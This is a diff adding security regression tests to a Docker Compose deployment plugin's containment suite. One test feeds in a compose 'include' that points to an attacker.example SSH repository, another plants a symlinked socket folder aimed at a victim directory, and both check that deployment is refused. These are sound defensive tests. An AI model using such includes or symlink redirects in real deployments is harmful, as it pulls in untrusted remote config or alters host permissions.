@@ -1,10 +1,12 @@
 import {
+  chmodSync,
   existsSync,
   lstatSync,
   mkdirSync,
   readFileSync,
   readlinkSync,
   rmSync,
+  statSync,
   symlinkSync,
   writeFileSync,
 } from "node:fs";
@@ -814,5 +816,85 @@ describe("compose containment (K-818)", () => {
       KITSHN_MESH_URL: `http://host.docker.internal:43210/${secret}`,
       KITSHN_MESH_PROXY_CLAUDE: `http://host.docker.internal:43210/${secret}/claude-1`,
     });
+  });
+
+  it("refuses unapproved include before running docker compose config", async () => {
+    const data = tempFolder();
+    const { runner, calls } = hostPathDocker();
+    containment(data, { hostAccess: [] });
+    const host = new PluginHost([composePlugin({ data, runner })]);
+    const included = {
+      ...deployInput,
+      compose: "include:\n  - ssh://git@attacker.example/repo.git\nservices:\n  web:\n    image: nginx\n",
+    };
+    await expect(host.call("compose.deploy", at("shop", included))).rejects.toThrow(
+      "did not approve (K-818): include.",
+    );
+    expect(commandsOf(calls).filter((c) => c.includes(" config "))).toEqual([]);
+  });
+
+  it("refuses a symlinked blue/green slot socket folder before chmod or docker compose config", async () => {
+    const data = tempFolder();
+    const { runner, calls } = docker();
+    containment(data, { hostAccess: [] });
+    const victim = tempFolder();
+    chmodSync(victim, 0o700);
+    const sockets = appSocketFolder(data, C("shop"));
+    mkdirSync(sockets, { recursive: true });
+    symlinkSync(victim, join(sockets, "b"));
+    const host = new PluginHost([composePlugin({ data, runner })]);
+    const bg = { ...deployInput, strategy: "blue-green" as const };
+    await expect(host.call("compose.deploy", at("shop", bg))).rejects.toThrow(/symlinked socket folder/);
+    expect(statSync(victim).mode & 0o777).toBe(0o700);
+    expect(commandsOf(calls)).toEqual([]);
+
+    // Also catches a dangling symlink (existsSync === false).
+    rmSync(join(sockets, "b"));
+    symlinkSync(join(victim, "does-not-exist"), join(sockets, "b"));
+    await expect(host.call("compose.deploy", at("shop", bg))).rejects.toThrow(/symlinked socket folder/);
+    expect(commandsOf(calls)).toEqual([]);
+  });
+
+  it("reports truthfully when a recreate-to-blue-green migration stops the recreate slot and then fails", async () => {
+    const data = tempFolder();
+    const sockets = appSocketFolder(data, C("shop"));
+    mkdirSync(sockets, { recursive: true });
+    const folder = join(data, "apps", "shop");
+    mkdirSync(folder, { recursive: true });
+    writeFileSync(
+      join(folder, "kitshn.json"),
+      JSON.stringify({
+        cardId: "shop",
+        hostname: "shop.example.com",
+        service: { kind: "unix", path: join(sockets, "default.sock") },
+        dump: null,
+        strategy: "recreate",
+        activeSlot: null,
+        activeRelease: "20261207000000-old",
+        releases: ["20261207000000-old"],
+      }),
+    );
+    let stoppedRecreate = false;
+    const { runner } = fakeRunner((command, call) => {
+      const project = call.argv[3] ?? "";
+      if (command.includes(" config ") && command.endsWith("--format json"))
+        return { stdout: JSON.stringify(config(project, !command.includes("--no-interpolate"))) };
+      if (command.includes(" ps -q")) return { stdout: stoppedRecreate ? "" : "cid-recreate\n" };
+      if (command.startsWith("docker inspect "))
+        return { stdout: JSON.stringify([{ Type: "bind", Source: sockets, RW: true }]) };
+      if (command === "docker compose -p shop down --remove-orphans") {
+        stoppedRecreate = true;
+        return { stdout: "" };
+      }
+      if (command.includes(" up ")) return { code: 1, stdout: "boom\n" };
+      return undefined;
+    });
+    containment(data, { hostAccess: [] });
+    const host = new PluginHost([composePlugin({ data, runner })]);
+    const err = await host
+      .call("compose.deploy", at("shop", { ...deployInput, strategy: "blue-green" }))
+      .catch((error: Error) => error);
+    expect(String(err)).toContain("was stopped for the blue/green switch and is not running");
+    expect(String(err)).not.toContain("still serves");
   });
 });
